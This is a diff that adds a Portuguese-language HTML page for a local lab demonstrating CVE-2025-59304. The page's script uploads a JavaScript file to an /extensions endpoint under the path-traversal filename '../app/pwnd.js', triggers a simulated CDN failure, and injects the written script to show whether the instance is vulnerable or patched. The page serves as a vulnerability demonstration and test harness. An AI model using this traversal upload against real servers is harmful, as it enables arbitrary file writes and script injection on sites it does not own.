@@ -1,0 +1,141 @@
+<!doctype html>
+<html lang="pt-BR">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Laboratorio CVE-2025-59304</title>
+  <style>
+    :root { color-scheme: dark; font: 16px/1.5 system-ui, sans-serif; }
+    body { max-width: 760px; margin: 4rem auto; padding: 0 1.25rem; background: #111827; color: #e5e7eb; }
+    h1 { line-height: 1.2; }
+    .card { padding: 1.25rem; border: 1px solid #374151; border-radius: 12px; background: #1f2937; }
+    .version { color: #fbbf24; font-weight: 700; }
+    .patched { color: #86efac; }
+    #site-status { padding: .8rem; border: 1px solid #4b5563; border-radius: 6px; }
+    #site-status.modified { border-color: #ef4444; background: #450a0a; color: #fecaca; font-weight: 700; }
+    label, button { display: block; margin-top: 1rem; }
+    input { display: block; margin-top: .5rem; }
+    button { padding: .7rem 1rem; border: 0; border-radius: 6px; background: #2563eb; color: white; font: inherit; cursor: pointer; }
+    button:disabled { opacity: .6; cursor: wait; }
+    pre { min-height: 4rem; overflow-wrap: anywhere; white-space: pre-wrap; }
+    .note { color: #9ca3af; font-size: .92rem; }
+  </style>
+</head>
+<body>
+  <h1>Demonstracao local: CVE-2025-59304</h1>
+  <section class="card">
+    <h2>Site de demonstracao</h2>
+    <p id="site-status">Estado normal: nenhum script substituido.</p>
+    <p>Instancia: <span id="version" class="version">verificando...</span></p>
+    <p>Selecione o arquivo <code>poc/pwnd.js</code> (ate 1 MiB). O laboratorio grava em um destino fixo e rejeita outros arquivos ou caminhos.</p>
+    <form id="upload-form">
+      <label for="file">Arquivo para enviar</label>
+      <input id="file" name="file" type="file" accept=".js,application/javascript" required>
+      <button id="submit" type="submit">Enviar e verificar</button>
+    </form>
+    <pre id="result" aria-live="polite">Aguardando arquivo.</pre>
+    <p class="note">O script aceito so altera este aviso visual. A falha do CDN e simulada para preservar o arquivo gravado. O laboratorio e local e limitado ao destino de demonstracao.</p>
+  </section>
+  <script>
+    const form = document.querySelector('#upload-form')
+    const fileInput = document.querySelector('#file')
+    const button = document.querySelector('#submit')
+    const result = document.querySelector('#result')
+    const versionLabel = document.querySelector('#version')
+    let version = 'unknown'
+
+    const injectDemoScript = () => new Promise(resolve => {
+      const injectedScript = document.createElement('script')
+      injectedScript.src = `/pwnd.js?run=${Date.now()}`
+      injectedScript.onload = () => resolve(true)
+      injectedScript.onerror = () => resolve(false)
+      document.head.append(injectedScript)
+    })
+
+    fetch('/health')
+      .then(response => response.json())
+      .then(health => {
+        version = health.version
+        versionLabel.textContent = `${health.version} (porta ${health.port})`
+        if (health.version.startsWith('patched')) versionLabel.classList.add('patched')
+      })
+      .catch(() => {
+        versionLabel.textContent = 'nao foi possivel consultar /health'
+      })
+
+    fetch(`/pwnd.js?check=${Date.now()}`, { cache: 'no-store' })
+      .then(async response => {
+        if (response.status === 404) return
+        if (!response.ok) throw new Error(`Falha ao verificar script de demonstracao: HTTP ${response.status}`)
+        if (!await injectDemoScript()) throw new Error('Nao foi possivel carregar o script de demonstracao.')
+      })
+      .catch(error => {
+        result.textContent = `Erro ao verificar a pagina: ${error.message}`
+      })
+
+    form.addEventListener('submit', async event => {
+      event.preventDefault()
+      const file = fileInput.files[0]
+      if (!file) return
+      if (file.size > 1024 * 1024) {
+        result.textContent = 'Arquivo acima do limite de 1 MiB.'
+        return
+      }
+
+      button.disabled = true
+      const siteStatus = document.querySelector('#site-status')
+      siteStatus.textContent = 'Estado normal: nenhum script substituido.'
+      siteStatus.classList.remove('modified')
+      delete document.documentElement.dataset.demoTampered
+      result.textContent = 'Enviando para o laboratorio local...'
+      try {
+        const healthResponse = await fetch('/health')
+        if (!healthResponse.ok) throw new Error(`Falha ao consultar a instancia: HTTP ${healthResponse.status}`)
+        const health = await healthResponse.json()
+        version = health.version
+        versionLabel.textContent = `${health.version} (porta ${health.port})`
+
+        const toggle = await fetch('/lab/cdn-fail?enabled=1', { method: 'POST' })
+        if (!toggle.ok) throw new Error(`Falha ao preparar o CDN simulado: HTTP ${toggle.status}`)
+
+        const body = new FormData()
+        body.append('file', file, '../app/pwnd.js')
+        const upload = await fetch('/extensions', { method: 'POST', body })
+        const uploadResult = await upload.json()
+
+        const evidence = await fetch(`/pwnd.js?check=${Date.now()}`, { cache: 'no-store' })
+        const expectedUploadFailure = upload.status === 500
+          && uploadResult.receivedOriginalName === '../app/pwnd.js'
+        let scriptExecuted = false
+        if (expectedUploadFailure && version.startsWith('vulnerable') && evidence.status === 200) {
+          scriptExecuted = await injectDemoScript()
+        }
+        let message = 'INCONCLUSIVO: confira os codigos HTTP e a resposta abaixo.'
+        if (expectedUploadFailure && version.startsWith('vulnerable') && evidence.status === 200 && scriptExecuted) {
+          message = 'VULNERAVEL: o script gravado fora de /tmp alterou esta pagina.'
+        } else if (expectedUploadFailure && version.startsWith('patched') && evidence.status === 404) {
+          message = 'CORRIGIDO: o script ficou confinado ao diretorio temporario e nao alterou a pagina.'
+        }
+        result.textContent = [
+          `Resultado: ${message}`,
+          `Instancia: ${version}`,
+          `HTTP do upload: ${upload.status}`,
+          `HTTP do script de prova: ${evidence.status}`,
+          `Script executado: ${scriptExecuted ? 'sim' : 'nao'}`,
+          `Resposta: ${JSON.stringify(uploadResult)}`,
+        ].filter(Boolean).join('\n')
+
+      } catch (error) {
+        result.textContent = `Erro na demonstracao: ${error.message}`
+      } finally {
+        try {
+          await fetch('/lab/cdn-fail?enabled=0', { method: 'POST' })
+        } catch (error) {
+          result.textContent += `\nAviso: nao foi possivel desativar a falha simulada do CDN: ${error.message}`
+        }
+        button.disabled = false
+      }
+    })
+  </script>
+</body>
+</html>
